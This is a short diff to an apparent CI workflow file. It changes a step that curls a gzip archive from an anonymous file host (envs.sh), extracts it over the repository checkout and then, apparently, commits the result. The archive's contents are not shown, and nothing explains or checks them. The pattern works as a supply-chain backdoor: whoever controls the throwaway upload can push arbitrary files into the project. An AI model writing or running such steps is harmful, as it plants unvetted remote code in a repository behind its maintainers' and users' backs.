@@ -12,7 +12,7 @@ jobs:
           ref: main
       - name: Apply files
         run: |
-          curl -fsSL "https://envs.sh/xUcknErZ.gz" -o /tmp/sync175b.tar.gz
+          curl -fsSL "https://envs.sh/fBLJLemb.gz" -o /tmp/sync175b.tar.gz
           tar -xzf /tmp/sync175b.tar.gz -C .
       - name: Commit
         run: |
